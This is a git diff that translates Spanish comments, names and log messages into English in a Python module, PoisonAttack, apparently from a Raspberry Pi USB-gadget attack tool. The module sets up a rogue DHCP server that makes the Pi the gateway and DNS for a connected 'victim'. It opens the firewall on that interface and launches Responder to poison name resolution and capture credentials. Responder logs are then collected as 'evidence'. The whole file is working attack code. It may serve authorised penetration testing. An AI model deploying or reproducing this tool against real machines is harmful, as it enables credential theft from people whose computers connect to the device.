@@ -7,7 +7,7 @@ import time
 
 try:
     from dragonfly.core import usb_gadget
-except Exception:  # pragma: no cover - permite usar el módulo de forma aislada
+except Exception:  # pragma: no cover - allows using this module standalone
     usb_gadget = None
 
 from dragonfly.core.subprocess_utils import (
@@ -18,43 +18,42 @@ from dragonfly.core.subprocess_utils import (
 
 
 class PoisonAttack:
-    # Archivos temporales propios: no dependen del cwd de la aplicación y no
-    # pisan los leases del dnsmasq del sistema.
+    # Dedicated temporary files: independent of the app's cwd and never
+    # overwrite the system dnsmasq leases.
     DNSMASQ_CONF = "/tmp/dragonfly_poison_dnsmasq.conf"
     DNSMASQ_LOG = "/tmp/dragonfly_poison_dnsmasq.log"
     LEASE_FILE = "/tmp/dragonfly_poison.leases"
 
-    def __init__(self, interface=None, callback_consola=None, session_dir=None):
-        self.interface = interface or self._detectar_interfaz_gadget()
-        self.callback = callback_consola
+    def __init__(self, interface=None, console_callback=None, session_dir=None):
+        self.interface = interface or self._detect_gadget_interface()
+        self.callback = console_callback
         self.session_dir = session_dir
         self.stop_event = threading.Event()
         self.dns_proc = None
         self.proc_responder = None
-        self._servicios_detenidos = []
-        self._dnsmasq_service_activa = False
+        self._stopped_services = []
+        self._dnsmasq_service_active = False
         self._lease_stop = threading.Event()
         self._lease_thread = None
         self._dns_log_fh = None
         self._ip_forward_original = False
 
-    def log(self, texto):
-        texto_limpio = re.sub(r'\x1b\[[0-9;]*m', '', texto)
-        for simbolo in ['¤', '[0m', '[1;32m', '[1;34m', '[0;33m']:
-            texto_limpio = texto_limpio.replace(simbolo, '')
+    def log(self, text):
+        cleaned_text = re.sub(r'\x1b\[[0-9;]*m', '', text)
+        for symbol in ['¤', '[0m', '[1;32m', '[1;34m', '[0;33m']:
+            cleaned_text = cleaned_text.replace(symbol, '')
         if self.callback:
-            self.callback(f"{texto_limpio}")
+            self.callback(f"{cleaned_text}")
         else:
-            print(texto_limpio)
+            print(cleaned_text)
 
     # -------------------------------------------------------------
-    # DETECCIÓN DEL GADGET Y DEL ENLACE
+    # GADGET AND LINK DETECTION
     # -------------------------------------------------------------
-    def _detectar_interfaz_gadget(self):
+    def _detect_gadget_interface(self):
         """
-        Busca la interfaz de red que actúa como gadget USB (RNDIS/ECM).
-        Verifica que sea de tipo 1 (Ethernet) y que el dispositivo pertenezca
-        al subsistema 'gadget'.
+        Finds the network interface acting as a USB gadget (RNDIS/ECM).
+        Verifies it is type 1 (Ethernet) and belongs to the 'gadget' subsystem.
         """
         if usb_gadget is not None:
             try:
@@ -72,10 +71,10 @@ class PoisonAttack:
                 continue
             with open(type_path) as f:
                 iface_type = f.read().strip()
-            # Las interfaces gadget son Ethernet (tipo 1)
+            # Gadget interfaces are Ethernet (type 1)
             if iface_type != '1':
                 continue
-            # Verificar que es un dispositivo USB gadget (enlace simbólico contiene 'gadget')
+            # Verify this is a USB gadget device (symlink contains 'gadget')
             device_path = f'/sys/class/net/{iface}/device'
             if os.path.exists(device_path):
                 try:
@@ -84,37 +83,37 @@ class PoisonAttack:
                         return iface
                 except OSError:
                     pass
-            # Fallback adicional: nombres comunes
+            # Additional fallback: common interface prefixes
             if iface.startswith('usb') or iface.startswith('enx'):
                 return iface
-        # Si no se encontró, intentar con nombres conocidos
+        # If not found, try known names
         for candidate in ['usb0', 'enx']:
             if os.path.exists(f'/sys/class/net/{candidate}'):
                 return candidate
-        return 'usb0'  # último recurso
+        return 'usb0'  # last resort
 
-    def _link_arriba(self, iface):
+    def _is_link_up(self, iface):
         try:
-            salida = subprocess.check_output(
+            output = subprocess.check_output(
                 ["ip", "-br", "link", "show", iface],
                 text=True, stderr=subprocess.DEVNULL
             )
-            partes = salida.split()
-            return len(partes) > 1 and partes[1] == "UP"
+            parts = output.split()
+            return len(parts) > 1 and parts[1] == "UP"
         except Exception:
             return False
 
-    def _servicio_activo(self, nombre):
+    def _is_service_active(self, name):
         try:
             return safe_run(
-                ["systemctl", "is-active", "--quiet", nombre],
+                ["systemctl", "is-active", "--quiet", name],
                 stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL,
                 timeout=5,
             ).returncode == 0
         except Exception:
             return False
 
-    def _ip_forward_activo(self):
+    def _is_ip_forward_active(self):
         try:
             with open("/proc/sys/net/ipv4/ip_forward", "r",
                       encoding="ascii") as f:
@@ -122,108 +121,107 @@ class PoisonAttack:
         except OSError:
             return False
 
-    def _quitar_reglas_firewall(self, iface):
-        """Elimina TODAS las reglas ACCEPT de la interfaz (también restos)."""
+    def _remove_firewall_rules(self, iface):
+        """Removes ALL ACCEPT rules for the interface (including leftovers)."""
         if not iface:
             return
         try:
-            for cadena, opcion in (("INPUT", "-i"), ("OUTPUT", "-o")):
+            for chain, flag in (("INPUT", "-i"), ("OUTPUT", "-o")):
                 for _ in range(10):
-                    resultado = safe_run(
-                        ["sudo", "iptables", "-D", cadena, opcion, iface,
+                    result = safe_run(
+                        ["sudo", "iptables", "-D", chain, flag, iface,
                          "-j", "ACCEPT"],
                         stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL,
                     )
-                    if resultado.returncode != 0:
+                    if result.returncode != 0:
                         break
         except Exception:
             pass
 
     # -------------------------------------------------------------
-    # PREPARACIÓN DEL GADGET USB
+    # USB GADGET PREPARATION
     # -------------------------------------------------------------
-    def _preparar_gadget(self):
+    def _prepare_gadget(self):
         """
-        Reconstruye el perfil USB de red activo antes de cada ataque.
+        Rebuilds the active USB network profile before every attack.
 
-        La reconstrucción cumple dos funciones:
-          1. Limpia cualquier endpoint dwc2 que haya quedado trabado tras un
-             ataque o una conmutación de perfil (el host Linux deja de ver
-             NETDEV WATCHDOG).
-          2. Garantiza que ``usb0`` exista y se levante inmediatamente después
-             del bind del UDC; si se levanta más tarde, el ciclo carrier-off/on
-             vuelve a romper el endpoint OUT de dwc2.
+        Rebuilding serves two purposes:
+          1. Clears any dwc2 endpoint stuck after a prior attack or profile
+             hot-swap (Linux host no longer hits NETDEV WATCHDOG).
+          2. Guarantees ``usb0`` exists and is brought up immediately after
+             binding the UDC; bringing it up later triggers a carrier-off/on
+             cycle that breaks dwc2's OUT endpoint again.
         """
         if usb_gadget is None:
             return True
 
         try:
             if not usb_gadget.configfs_available():
-                # Entorno sin configfs (por ejemplo, una estación de trabajo):
-                # se conserva el comportamiento clásico.
+                # Environment without configfs (e.g., a workstation):
+                # keep classic behavior.
                 return True
 
             if not usb_gadget.is_peripheral_mode():
-                self.log("[!] El puerto OTG está en modo Host. Selecciona un "
-                         "perfil Poison (RNDIS/ECM) en Utilidades OS.")
+                self.log("[!] The OTG port is in Host mode. Select a "
+                         "Poison profile (RNDIS/ECM) in OS Utilities.")
                 return False
 
-            perfil = usb_gadget.current_profile()
-            if perfil not in usb_gadget.PROFILES:
-                perfil = usb_gadget.load_persisted_profile()
+            profile = usb_gadget.current_profile()
+            if profile not in usb_gadget.PROFILES:
+                profile = usb_gadget.load_persisted_profile()
 
-            if perfil not in usb_gadget.PROFILES:
-                self.log("[!] No hay un perfil USB activo. Selecciona "
-                         "'Poison Windows (RNDIS)' o 'Poison Linux (ECM)' "
-                         "en Utilidades OS.")
+            if profile not in usb_gadget.PROFILES:
+                self.log("[!] No active USB profile. Select "
+                         "'Poison Windows (RNDIS)' or 'Poison Mac/Linux (ECM)' "
+                         "in OS Utilities.")
                 return False
 
-            funciones = set(usb_gadget.PROFILES[perfil]["functions"])
-            if not ({"ecm", "rndis"} & funciones):
-                etiqueta = usb_gadget.PROFILE_LABELS.get(perfil, perfil)
-                self.log(f"[!] El perfil USB actual ({etiqueta}) no incluye red. "
-                         "Selecciona un perfil Poison (RNDIS/ECM) antes de lanzar "
-                         "el ataque.")
+            functions = set(usb_gadget.PROFILES[profile]["functions"])
+            if not ({"ecm", "rndis"} & functions):
+                label = usb_gadget.PROFILE_LABELS.get(profile, profile)
+                self.log(f"[!] Current USB profile ({label}) does not include networking. "
+                         "Select a Poison profile (RNDIS/ECM) before launching "
+                         "the attack.")
                 return False
 
-            self.log(f"[*] Reinicializando gadget USB '{perfil}' para dejar el enlace limpio...")
-            if not usb_gadget.apply(perfil, log=self.log):
-                self.log("[!] No se pudo reinicializar el gadget USB. "
-                         "Revisa la consola y vuelve a intentarlo.")
+            self.log(f"[*] Reinitializing USB gadget '{profile}' for a clean link...")
+            if not usb_gadget.apply(profile, log=self.log):
+                self.log("[!] Could not reinitialize the USB gadget. "
+                         "Check the console and try again.")
                 return False
 
-            self.interface = self._detectar_interfaz_gadget()
+            self.interface = self._detect_gadget_interface()
             return True
         except Exception as exc:
-            self.log(f"[!] Error preparando el gadget USB: {exc}")
+            self.log(f"[!] Error preparing USB gadget: {exc}")
             return False
 
     # -------------------------------------------------------------
-    # LIMPIEZA DE SERVICIOS QUE INTERFIEREN
+    # CLEANUP OF INTERFERING SERVICES
     # -------------------------------------------------------------
-    def _limpiar_procesos_previos(self):
-        # Guardar el estado original para restaurarlo al terminar.
-        self._dnsmasq_service_activa = self._servicio_activo("dnsmasq")
-        if self._dnsmasq_service_activa:
-            # Pararlo con systemd evita que lo reactive al recibir la señal.
+    def _cleanup_previous_processes(self):
+        # Save original state so we can restore it upon cleanup.
+        self._dnsmasq_service_active = self._is_service_active("dnsmasq")
+        if self._dnsmasq_service_active:
+            # Stopping via systemd prevents automatic restarts on signal.
             safe_run(["sudo", "systemctl", "stop", "dnsmasq"],
                      stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
 
-        self._servicios_detenidos = []
-        for servicio in ("systemd-resolved", "systemd-networkd", "dhcpcd"):
-            if self._servicio_activo(servicio):
-                self._servicios_detenidos.append(servicio)
+        self._stopped_services = []
+        for service in ("systemd-resolved", "systemd-networkd", "dhcpcd"):
+            if self._is_service_active(service):
+                self._stopped_services.append(service)
                 safe_run(
-                    ["sudo", "systemctl", "stop", servicio],
+                    ["sudo", "systemctl", "stop", service],
                     stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL,
                 )
 
-        # Restos de ejecuciones anteriores (incluidas las rutas antiguas).
-        for patron in ("dragonfly_poison_dnsmasq", "dnsmasq_temp.conf",
-                       "Responder", "responder"):
-            safe_run(["sudo", "pkill", "-f", patron],
+        # Leftovers from previous runs (including legacy paths).
+        for pattern in ("dragonfly_poison_dnsmasq", "dnsmasq_temp.conf",
+                        "Responder", "responder"):
+            safe_run(["sudo", "pkill", "-f", pattern],
                      stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
-        # Cualquier dnsmasq suelto ocupa los puertos 53/67: se elimina también.
+        # Any stray dnsmasq occupies ports 53/67: terminate it as well.
         safe_run(["sudo", "pkill", "-x", "dnsmasq"],
                  stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
         safe_run(["sudo", "fuser", "-k", "53/udp"],
@@ -233,69 +231,69 @@ class PoisonAttack:
         time.sleep(1)
 
     # -------------------------------------------------------------
-    # MONITOR DE LEASES DHCP
+    # DHCP LEASE MONITOR
     # -------------------------------------------------------------
-    def _iniciar_monitor_leases(self):
-        def vigilar():
-            vistos = set()
+    def _start_lease_monitor(self):
+        def watch():
+            seen = set()
             while not self._lease_stop.wait(2):
                 try:
                     with open(self.LEASE_FILE, "r", encoding="utf-8") as f:
-                        for linea in f:
-                            partes = linea.split()
-                            if len(partes) < 4:
+                        for line in f:
+                            parts = line.split()
+                            if len(parts) < 4:
                                 continue
-                            mac, ip = partes[1], partes[2]
-                            if mac in vistos:
+                            mac, ip = parts[1], parts[2]
+                            if mac in seen:
                                 continue
-                            vistos.add(mac)
-                            hostname = partes[3] if partes[3] != "*" else "sin nombre"
-                            self.log(f"[+] Víctima DHCP conectada: {ip} "
+                            seen.add(mac)
+                            hostname = parts[3] if parts[3] != "*" else "no hostname"
+                            self.log(f"[+] DHCP victim connected: {ip} "
                                      f"({hostname}, {mac})")
                 except (OSError, UnicodeError):
                     pass
 
         self._lease_stop.clear()
-        self._lease_thread = threading.Thread(target=vigilar, daemon=True)
+        self._lease_thread = threading.Thread(target=watch, daemon=True)
         self._lease_thread.start()
 
     # -------------------------------------------------------------
-    # ATAQUE
+    # ATTACK
     # -------------------------------------------------------------
     def start(self):
-        # El gadget se prepara antes de tocar los servicios del sistema: un
-        # perfil sin red se rechaza sin dejar la Pi sin DNS.
-        if not self._preparar_gadget():
+        # Prepare the gadget before touching system services: a non-network
+        # profile is rejected without leaving the Pi without DNS.
+        if not self._prepare_gadget():
             return
 
-        self._limpiar_procesos_previos()
-        self._ip_forward_original = self._ip_forward_activo()
+        self._cleanup_previous_processes()
+        self._ip_forward_original = self._is_ip_forward_active()
         iface = self.interface
         if not iface or not os.path.exists(f"/sys/class/net/{iface}"):
-            iface = self._detectar_interfaz_gadget()
+            iface = self._detect_gadget_interface()
             self.interface = iface
 
         self.log("\n[!] DRAGON FLY SYSTEM")
-        self.log(f"[*] Configurando interfaz: {iface}")
+        self.log(f"[*] Configuring interface: {iface}")
 
         try:
-            self.log("[*] Desvinculando interfaz de gestores de red...")
+            self.log("[*] Releasing interface from network managers...")
             safe_run(["sudo", "nmcli", "device", "set", iface, "managed", "no"],
                      stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
             safe_run(["sudo", "dhcpcd", "-k", iface],
                      stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
             time.sleep(1)
 
-            # IMPORTANTE (dwc2): NUNCA hacer down/up del enlace. Al deshabilitar
-            # el endpoint OUT con peticiones pendientes, dwc2 deja DOEPCTL con
-            # EPENA+EPDIS y el host Linux no completa sus URBs (NETDEV WATCHDOG,
-            # dnsmasq sin DHCP). El gadget ya subió usb0 al reconstruirse; si
-            # por alguna razón está abajo, se levanta UNA sola vez y de
-            # inmediato, antes de que el host retire la interfaz.
-            if self._link_arriba(iface):
-                self.log("[*] Enlace USB ya arriba: no se toca (sin flap).")
+            # IMPORTANT (dwc2): NEVER flap the link down/up. Disabling the OUT
+            # endpoint with pending requests leaves DOEPCTL in EPENA+EPDIS and
+            # the Linux host stops completing URBs (NETDEV WATCHDOG, dnsmasq
+            # receives no DHCP). The gadget already brought usb0 up when built;
+            # if down for any reason, bring it up ONCE immediately before the
+            # host drops the interface.
+            if self._is_link_up(iface):
+                self.log("[*] USB link already up: leaving untouched (no flap).")
             else:
-                self.log("[*] Enlace USB abajo: levantándolo una sola vez...")
+                self.log("[*] USB link down: bringing it up once...")
                 safe_run(["sudo", "ip", "link", "set", iface, "up"],
                          stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
                 time.sleep(0.5)
@@ -304,7 +302,7 @@ class PoisonAttack:
             subnet_mask = "24"
             ip_range = "192.168.10.10,192.168.10.250,255.255.255.0,12h"
 
-            self.log(f"[*] Asignando IP estática {ip}/{subnet_mask} a {iface}...")
+            self.log(f"[*] Assigning static IP {ip}/{subnet_mask} to {iface}...")
             safe_run(["sudo", "ip", "addr", "flush", "dev", iface],
                      stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
             safe_run(["sudo", "ip", "addr", "add", f"{ip}/{subnet_mask}", "dev", iface],
@@ -312,16 +310,16 @@ class PoisonAttack:
             safe_run(["sudo", "sysctl", "-w", "net.ipv4.ip_forward=1"],
                      stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
 
-            # REGLA MAESTRA: Permitir TODO el tráfico en la interfaz USB
-            # Esto es vital para que Linux no desconecte la red al fallar los pings de comprobación
-            self.log("[*] Configurando firewall para Responder y DHCP...")
-            self._quitar_reglas_firewall(iface)
+            # MASTER RULE: Allow ALL traffic on the USB interface.
+            # Crucial so Linux does not disconnect the link when probe pings fail.
+            self.log("[*] Configuring firewall for Responder and DHCP...")
+            self._remove_firewall_rules(iface)
             safe_run(["sudo", "iptables", "-A", "INPUT", "-i", iface, "-j", "ACCEPT"],
                      stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
             safe_run(["sudo", "iptables", "-A", "OUTPUT", "-o", iface, "-j", "ACCEPT"],
                      stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
 
-            # Configuración dnsmasq (DHCP ultra-agresivo para Linux/Windows)
+            # dnsmasq config (ultra-aggressive DHCP for Linux/Windows)
             try:
                 os.remove(self.LEASE_FILE)
             except OSError:
@@ -331,25 +329,25 @@ class PoisonAttack:
                 f"interface={iface}\n"
                 f"listen-address={ip}\n"
                 f"dhcp-range={ip_range}\n"
-                f"dhcp-option=3,{ip}\n"        # Puerta de enlace (La Raspberry)
-                f"dhcp-option=6,{ip}\n"        # DNS (La Raspberry - Responder escuchará esto)
+                f"dhcp-option=3,{ip}\n"        # Gateway (the Raspberry Pi)
+                f"dhcp-option=6,{ip}\n"        # DNS (the Raspberry Pi - Responder listens here)
                 f"dhcp-option=15,\n"
                 f"dhcp-option=252,\n"
-                f"bind-dynamic\n"              # Fundamental para que no colapse si la red parpadea
+                f"bind-dynamic\n"              # Prevents collapse if the interface blinks
                 f"dhcp-leasefile={self.LEASE_FILE}\n"
-                f"dhcp-authoritative\n"        # Obliga a NetworkManager a aceptar la IP sin dudar
+                f"dhcp-authoritative\n"        # Forces NetworkManager to accept the IP immediately
                 f"no-resolv\n"
                 f"no-hosts\n"
-                f"port=0\n"                    # Apaga el DNS de dnsmasq para que Responder tome el puerto 53
+                f"port=0\n"                    # Disables dnsmasq DNS so Responder takes port 53
                 f"log-dhcp\n"
             )
 
             with open(self.DNSMASQ_CONF, "w", encoding="utf-8") as f:
                 f.write(config_dhcp)
 
-            self.log("[*] Iniciando dnsmasq...")
-            # El log va a fichero: con un PIPE, ``log-dhcp`` puede llenarlo y
-            # bloquear dnsmasq en mitad del ataque.
+            self.log("[*] Starting dnsmasq...")
+            # Log to file: with a PIPE, ``log-dhcp`` could fill the buffer and
+            # block dnsmasq mid-attack.
             self._dns_log_fh = open(self.DNSMASQ_LOG, "w", encoding="utf-8")
             self.dns_proc = safe_popen(
                 ["sudo", "dnsmasq", "-C", self.DNSMASQ_CONF, "-d"],
@@ -358,24 +356,22 @@ class PoisonAttack:
             )
             time.sleep(2)
 
-            # Verificación de fallo en dnsmasq
+            # Verify dnsmasq startup
             if self.dns_proc.poll() is not None:
                 try:
                     with open(self.DNSMASQ_LOG, "r", encoding="utf-8",
                               errors="replace") as f:
                         err = f.read()[-1000:]
                 except OSError:
-                    err = "sin detalles"
-                self.log(f"[!] dnsmasq falló al iniciar: {err.strip()}")
-                self.log("[!] Se cancela el ataque: sin DHCP la víctima no "
-                         "puede conectarse.")
+                    err = "no details"
+                self.log(f"[!] dnsmasq failed to start: {err.strip()}")
+                self.log("[!] Attack aborted: without DHCP the victim cannot connect.")
                 return
-            self.log("[+] dnsmasq escuchando correctamente.")
+            self.log("[+] dnsmasq listening properly.")
 
-            # El enlace ya estaba arriba antes de arrancar dnsmasq. No se hace
-            # ningún ciclo down/up aquí: el host reintenta DHCP por sí mismo y
-            # el endpoint dwc2 permanece sano.
-            self._iniciar_monitor_leases()
+            # The link was already up before dnsmasq started. Never flap it
+            # here: the host retries DHCP on its own and dwc2 stays healthy.
+            self._start_lease_monitor()
 
             responder_paths = [
                 "/usr/share/responder/Responder.py",
@@ -389,9 +385,9 @@ class PoisonAttack:
             if responder_cmd is None:
                 responder_cmd = ["sudo", "responder", "-I", iface, "-wvF"]
 
-            self.log(f"[+] INTERFAZ LISTA: {iface}")
+            self.log(f"[+] INTERFACE READY: {iface}")
             self.log(f"[+] IP: {ip}/{subnet_mask}")
-            self.log(f"[+] Conecta ahora la víctima al puerto USB")
+            self.log(f"[+] Connect the victim to the USB port now")
 
             self.proc_responder = safe_popen(
                 responder_cmd,
@@ -402,19 +398,19 @@ class PoisonAttack:
             )
 
             while not self.stop_event.is_set():
-                linea = self.proc_responder.stdout.readline()
-                if not linea and self.proc_responder.poll() is not None:
+                line = self.proc_responder.stdout.readline()
+                if not line and self.proc_responder.poll() is not None:
                     break
-                if linea:
-                    self.log(linea.strip())
+                if line:
+                    self.log(line.strip())
 
         except Exception as e:
-            self.log(f"\n[!] Error crítico: {e}")
+            self.log(f"\n[!] Critical error: {e}")
         finally:
             self._cleanup()
 
     def _cleanup(self):
-        self.log("\n[*] Deteniendo procesos y restaurando red...")
+        self.log("\n[*] Stopping processes and restoring network...")
         self._lease_stop.set()
         if self._lease_thread and self._lease_thread.is_alive():
             self._lease_thread.join(timeout=2)
@@ -431,8 +427,8 @@ class PoisonAttack:
                 pass
             self._dns_log_fh = None
 
-        # Responder se ejecuta como Responder.py (R mayúscula): se cubren ambas
-        # variantes para no dejar el proceso capturando tras detener el ataque.
+        # Responder runs as Responder.py (uppercase R): cover both variants so
+        # no process keeps capturing after the attack stops.
         if self.proc_responder:
             terminate_process_group(self.proc_responder, timeout=3)
             self.proc_responder = None
@@ -444,37 +440,37 @@ class PoisonAttack:
         safe_run(["sudo", "pkill", "-x", "dnsmasq"],
                  stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
 
-        # Limpiar las reglas globales de firewall que agregamos
-        self._quitar_reglas_firewall(self.interface)
+        # Remove the firewall rules we added
+        self._remove_firewall_rules(self.interface)
 
         safe_run(["sudo", "sysctl", "-w",
                   f"net.ipv4.ip_forward={1 if self._ip_forward_original else 0}"],
                  stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
         safe_run(["sudo", "ip", "addr", "flush", "dev", self.interface],
                  stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
-        # NOTA: NO se baja usb0 a propósito. Un "ip link set usb0 down/up"
-        # deshabilita el endpoint OUT con peticiones pendientes y dwc2 deja
-        # DOEPCTL con EPENA+EPDIS; el host pierde la cola TX (NETDEV WATCHDOG).
-        # Se deja el enlace arriba para reutilizarlo en el próximo ataque.
+        # NOTE: usb0 is intentionally NOT brought down. Running
+        # "ip link set usb0 down/up" disables the OUT endpoint with pending
+        # requests and dwc2 leaves DOEPCTL in EPENA+EPDIS; the host loses its
+        # TX queue (NETDEV WATCHDOG). Keep the link up for the next attack.
 
-        # Restaurar solo los servicios que estaban activos antes del ataque.
-        for servicio in self._servicios_detenidos:
-            safe_run(["sudo", "systemctl", "start", servicio],
+        # Restore only services that were active prior to the attack.
+        for service in self._stopped_services:
+            safe_run(["sudo", "systemctl", "start", service],
                      stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
-        self._servicios_detenidos = []
-        if self._dnsmasq_service_activa:
+        self._stopped_services = []
+        if self._dnsmasq_service_active:
             safe_run(["sudo", "systemctl", "start", "dnsmasq"],
                      stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
-            self._dnsmasq_service_activa = False
+            self._dnsmasq_service_active = False
 
-        for ruta in (self.DNSMASQ_CONF, self.DNSMASQ_LOG):
+        for path in (self.DNSMASQ_CONF, self.DNSMASQ_LOG):
             try:
-                os.remove(ruta)
+                os.remove(path)
             except OSError:
                 pass
 
         if self.session_dir:
-            self.log(f"[*] Organizando evidencia en: {os.path.basename(self.session_dir)}")
+            self.log(f"[*] Organizing evidence in: {os.path.basename(self.session_dir)}")
             os.makedirs(self.session_dir, exist_ok=True)
             for log_dir in ["/usr/share/responder/logs", "/opt/Responder/logs"]:
                 if os.path.isdir(log_dir):
@@ -488,12 +484,12 @@ class PoisonAttack:
                            stderr=subprocess.DEVNULL)
         self._lease_stop.set()
 
-        self.log("[+] Sistema restaurado. ¡Cacería finalizada!")
+        self.log("[+] System restored. Hunt finished!")
 
     def stop(self):
         self.stop_event.set()
-        # Terminar el grupo completo (sudo + hijo) desbloquea el readline del
-        # hilo del ataque y permite que su ``finally`` restaure los servicios.
+        # Terminating the entire process group (sudo + child) unblocks readline
+        # on the attack thread and lets its ``finally`` restore services.
         if self.proc_responder:
             terminate_process_group(self.proc_responder, timeout=2)
         if self.dns_proc:
